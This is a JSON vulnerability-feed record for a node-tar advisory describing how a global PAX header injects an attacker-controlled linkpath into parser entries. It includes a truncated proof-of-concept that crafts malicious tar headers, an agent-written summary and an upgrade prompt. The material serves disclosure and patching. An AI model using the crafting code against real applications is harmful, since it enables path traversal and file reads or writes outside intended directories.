@@ -1,0 +1,124 @@
+{
+  "id": "GHSA-ffhw-4r4q-5cwv",
+  "osv_id": "GHSA-ffhw-4r4q-5cwv",
+  "aliases": [
+    "CVE-2026-140239"
+  ],
+  "cves": [
+    "CVE-2026-140239"
+  ],
+  "feed_summary": "node-tar: Global PAX extended header injects attacker-controlled linkpath into tar.Parser entries, bypassing strict-mode validation",
+  "feed_details": "## Summary\n\nA tar archive with a **Global Extended Header** (PAX type `g`) with a `linkpath` field injects that value into every entry returned by `tar.Parser` , including plain `File` and `Directory` entries, with **zero warnings under `strict: true`**. This happens because `header.js`'s `#slurp()` correctly excludes `linkpath` from global headers, but `read-entry.js`'s `#slurp()` does not apply the same filter. Any application that consumes `tar.Parser` or `tar.list()` directly and uses `entry.linkpath` to build paths or create symlinks, without revalidating the value, can be made to read or write files outside the intended directory via a crafted symlink.\n\n---\n\n## Details\n\nThere are two separate `#slurp()` implementations apply Global Extended Header (`g`-type) fields to parsed state, and they filter different fields.\n\nIn `src/header.js`, `#slurp(ex, gex = false)` **correctly** excludes `linkpath` when `gex` is `true`:\n\n```js\n// header.js (correct)\nif (k === 'linkpath' && gex) continue;\n```\n\nIn `src/read-entry.js`, the equivalent method has **no such clause** — it only excludes `path`:\n\n```js\n// read-entry.js (bug: linkpath is not excluded)\nif (k === 'path' && gex) continue;\n// linkpath from the GEX is not filtered here\n```\n\nThe execution flow:\n\n1. `parse.js` calls `Pax.parse(meta, gex, true)` → stores the GEX object, including the `linkpath` field\n2. `header.js` decode runs `#slurp(gex, true)` → correctly skips `linkpath` → `header.linkpath` is empty\n3. `consumeHeader()` checks `header.linkpath` (empty) → the `\"linkpath forbidden in global header\"` warning **never fires**\n4. `ReadEntry` constructor runs `this.#slurp(gex, true)` → no `linkpath` filter → **`entry.linkpath` is set to the attacker's value with no warning raised**\n\nConfirmed against `tar@7.5.22`:\n\n- `node_modules/tar/dist/commonjs/read-entry.js` lines 122–132 (buggy `#slurp`)\n- `node_modules/tar/dist/commonjs/header.js` lines 184–194 (correct `#slurp`)\n\n**Scope note:** `tar`'s own extraction engine (`Unpack`, used by `tar.x()` / `tar.extract()`) has a separate guard, `STRIPABSOLUTEPATH`, that resolves `linkpath` relative to the entry's directory and rejects it if it escapes `cwd`. This guard fires **after** `ReadEntry` is constructed and blocks the traversal at extraction time:\n\n- `tar.x()` / `tar.extract()` → **not vulnerable** (confirmed: throws `TAR_ENTRY_ERROR: linkpath escapes extraction directory`)\n- `tar.Parser` / `tar.list()` direct consumers that trust `entry.linkpath` → **vulnerable**\n\n---\n\n## Proof of Concept\n\nEnvironment: Node.js v22.23.4, `tar@7.5.22`. Run: `npm install tar@7.5.22 && node <script>.js`\n\n### poc-tar1.js — zero-warning injection via `tar.Parser` with `strict: true`\n\n```js\nconst tar = require('tar')\n\nfunction padBlock(buf) {\n  const rem = buf.length % 512\n  return rem === 0 ? buf : Buffer.concat([buf, Buffer.alloc(512 - rem)])\n}\nfunction mkHeader(fields) {\n  const b = Buffer.alloc(512, 0)\n  const ws = (s, off, len) =>\n    b.write(String(s || '').slice(0, len).padEnd(len, '\\0'), off, 'latin1')\n  const wo = (n, off, len) =>\n    ws(n.toString(8).padStart(len - 1, '0') + '\\0', off, len)\n  ws(fields.path  || 'file', 0,   100)\n  wo(fields.mode  || 0o644,  100, 8)\n  wo(0, 108, 8); wo(0, 116, 8)\n  wo(fields.size  || 0,      124, 12)\n  wo(Math.floor(Date.now() / 1000), 136, 12)\n  b.write('        ', 148, 'latin1')\n  ws(fields.type  || '0',    156, 1)\n  ws(fields.linkpath || '',  157, 100)\n  b.write('ustar\\000', 257, 'latin1')\n  b.write('00',        263, 'latin1')\n  let sum = 0\n  for (let i = 0; i < 512; i++) sum += b[i]\n  wo(sum, 148, 8)\n  return b\n}\nfunction mkGEX(kvpairs) {\n  let body = ''\n  for (const [k, v] of Object.entries(kvpairs)) {\n    const keyval = ` ${k}=${v}\\n`\n    const len = String(keyval.length).length + keyval.length\n    body += `${len} ${k}=${v}\\n`\n  }\n  const bodyBuf = Buffer.from(body, 'utf8')\n  const hdr = mkHeader({ path: 'GlobalPaxHeader', size: bodyBuf.length, type: 'g' })\n  return Buffer.concat([hdr, padBlock(bodyBuf)])",
+  "published": "2026-12-02T01:25:07Z",
+  "modified": "2026-12-02T01:45:50.622427386Z",
+  "severity": "HIGH",
+  "severity_source": "feed (GHSA-ffhw-4r4q-5cwv)",
+  "cvss": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:P/VC:L/VI:H/VA:L/SC:N/SI:N/SA:N",
+  "kev": false,
+  "kev_date_added": null,
+  "affected": [
+    {
+      "ecosystem": "npm",
+      "package": "tar",
+      "layer": "build-and-tooling",
+      "introduced": [],
+      "fixed": [
+        "8.0.0"
+      ],
+      "last_affected": [],
+      "purl": "pkg:npm/tar"
+    }
+  ],
+  "versions": [
+    "8.0.0"
+  ],
+  "has_fix": true,
+  "references": [
+    {
+      "type": "WEB",
+      "url": "https://github.com/isaacs/node-tar/security/advisories/GHSA-ffhw-4r4q-5cwv"
+    },
+    {
+      "type": "ADVISORY",
+      "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-140239"
+    },
+    {
+      "type": "WEB",
+      "url": "https://github.com/isaacs/node-tar/commit/f351e5b4a8916bc8c8f821d0ad926a17d26ea237"
+    },
+    {
+      "type": "PACKAGE",
+      "url": "https://github.com/isaacs/node-tar"
+    },
+    {
+      "type": "WEB",
+      "url": "https://github.com/isaacs/node-tar/releases/tag/v8.0.0"
+    }
+  ],
+  "source": {
+    "name": "OSV.dev / GitHub Advisory Database",
+    "url": "https://osv.dev/vulnerability/GHSA-ffhw-4r4q-5cwv",
+    "license": "CC-BY-4.0"
+  },
+  "parts": {
+    "GHSA-ffhw-4r4q-5cwv": {
+      "osv_id": "GHSA-ffhw-4r4q-5cwv",
+      "aliases": [
+        "CVE-2026-140239"
+      ],
+      "summary": "node-tar: Global PAX extended header injects attacker-controlled linkpath into tar.Parser entries, bypassing strict-mode validation",
+      "details": "## Summary\n\nA tar archive with a **Global Extended Header** (PAX type `g`) with a `linkpath` field injects that value into every entry returned by `tar.Parser` , including plain `File` and `Directory` entries, with **zero warnings under `strict: true`**. This happens because `header.js`'s `#slurp()` correctly excludes `linkpath` from global headers, but `read-entry.js`'s `#slurp()` does not apply the same filter. Any application that consumes `tar.Parser` or `tar.list()` directly and uses `entry.linkpath` to build paths or create symlinks, without revalidating the value, can be made to read or write files outside the intended directory via a crafted symlink.\n\n---\n\n## Details\n\nThere are two separate `#slurp()` implementations apply Global Extended Header (`g`-type) fields to parsed state, and they filter different fields.\n\nIn `src/header.js`, `#slurp(ex, gex = false)` **correctly** excludes `linkpath` when `gex` is `true`:\n\n```js\n// header.js (correct)\nif (k === 'linkpath' && gex) continue;\n```\n\nIn `src/read-entry.js`, the equivalent method has **no such clause** — it only excludes `path`:\n\n```js\n// read-entry.js (bug: linkpath is not excluded)\nif (k === 'path' && gex) continue;\n// linkpath from the GEX is not filtered here\n```\n\nThe execution flow:\n\n1. `parse.js` calls `Pax.parse(meta, gex, true)` → stores the GEX object, including the `linkpath` field\n2. `header.js` decode runs `#slurp(gex, true)` → correctly skips `linkpath` → `header.linkpath` is empty\n3. `consumeHeader()` checks `header.linkpath` (empty) → the `\"linkpath forbidden in global header\"` warning **never fires**\n4. `ReadEntry` constructor runs `this.#slurp(gex, true)` → no `linkpath` filter → **`entry.linkpath` is set to the attacker's value with no warning raised**\n\nConfirmed against `tar@7.5.22`:\n\n- `node_modules/tar/dist/commonjs/read-entry.js` lines 122–132 (buggy `#slurp`)\n- `node_modules/tar/dist/commonjs/header.js` lines 184–194 (correct `#slurp`)\n\n**Scope note:** `tar`'s own extraction engine (`Unpack`, used by `tar.x()` / `tar.extract()`) has a separate guard, `STRIPABSOLUTEPATH`, that resolves `linkpath` relative to the entry's directory and rejects it if it escapes `cwd`. This guard fires **after** `ReadEntry` is constructed and blocks the traversal at extraction time:\n\n- `tar.x()` / `tar.extract()` → **not vulnerable** (confirmed: throws `TAR_ENTRY_ERROR: linkpath escapes extraction directory`)\n- `tar.Parser` / `tar.list()` direct consumers that trust `entry.linkpath` → **vulnerable**\n\n---\n\n## Proof of Concept\n\nEnvironment: Node.js v22.23.4, `tar@7.5.22`. Run: `npm install tar@7.5.22 && node <script>.js`\n\n### poc-tar1.js — zero-warning injection via `tar.Parser` with `strict: true`\n\n```js\nconst tar = require('tar')\n\nfunction padBlock(buf) {\n  const rem = buf.length % 512\n  return rem === 0 ? buf : Buffer.concat([buf, Buffer.alloc(512 - rem)])\n}\nfunction mkHeader(fields) {\n  const b = Buffer.alloc(512, 0)\n  const ws = (s, off, len) =>\n    b.write(String(s || '').slice(0, len).padEnd(len, '\\0'), off, 'latin1')\n  const wo = (n, off, len) =>\n    ws(n.toString(8).padStart(len - 1, '0') + '\\0', off, len)\n  ws(fields.path  || 'file', 0,   100)\n  wo(fields.mode  || 0o644,  100, 8)\n  wo(0, 108, 8); wo(0, 116, 8)\n  wo(fields.size  || 0,      124, 12)\n  wo(Math.floor(Date.now() / 1000), 136, 12)\n  b.write('        ', 148, 'latin1')\n  ws(fields.type  || '0',    156, 1)\n  ws(fields.linkpath || '',  157, 100)\n  b.write('ustar\\000', 257, 'latin1')\n  b.write('00',        263, 'latin1')\n  let sum = 0\n  for (let i = 0; i < 512; i++) sum += b[i]\n  wo(sum, 148, 8)\n  return b\n}\nfunction mkGEX(kvpairs) {\n  let body = ''\n  for (const [k, v] of Object.entries(kvpairs)) {\n    const keyval = ` ${k}=${v}\\n`\n    const len = String(keyval.length).length + keyval.length\n    body += `${len} ${k}=${v}\\n`\n  }\n  const bodyBuf = Buffer.from(body, 'utf8')\n  const hdr = mkHeader({ path: 'GlobalPaxHeader', size: bodyBuf.length, type: 'g' })\n  return Buffer.concat([hdr, padBlock(bodyBuf)])",
+      "published": "2026-12-02T01:25:07Z",
+      "modified": "2026-12-02T01:45:50.622427386Z",
+      "severity": "HIGH",
+      "severity_source": "feed",
+      "cvss": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:P/VC:L/VI:H/VA:L/SC:N/SI:N/SA:N",
+      "affected": [
+        {
+          "ecosystem": "npm",
+          "package": "tar",
+          "layer": "build-and-tooling",
+          "introduced": [],
+          "fixed": [
+            "8.0.0"
+          ],
+          "last_affected": [],
+          "purl": "pkg:npm/tar"
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/isaacs/node-tar/security/advisories/GHSA-ffhw-4r4q-5cwv"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-140239"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/isaacs/node-tar/commit/f351e5b4a8916bc8c8f821d0ad926a17d26ea237"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/isaacs/node-tar"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/isaacs/node-tar/releases/tag/v8.0.0"
+        }
+      ]
+    }
+  },
+  "first_seen": "2026-12-02T07:30:16.008467+00:00",
+  "copy": {
+    "headline": "tar can plant a link target on every entry a parser returns",
+    "plain": "A global extended header can inject a link target into every entry tar's parser returns, including plain files and directories, with no warning even in strict mode. One parsing path excludes that field from global headers and another does not. An app that uses the parser or list output and trusts the link target to build paths or create links can be made to read or write outside the intended directory.",
+    "who": "If you use tar's parser or list output and trust an entry's link target.",
+    "urgency": "patch-now",
+    "source": "agent",
+    "written_at": "2026-12-02T07:50:13.569219+00:00",
+    "writer": "patchline-agent (Hermes)"
+  },
+  "fix_prompt": "In this project, upgrade the npm package tar to version 8.0.0 or later. Update package.json and the lockfile, reinstall dependencies, then run the full test suite and the build. Read tar's release notes between the current version and the target for breaking changes, and change only what the upgrade requires. Advisory: GHSA-ffhw-4r4q-5cwv."
+}
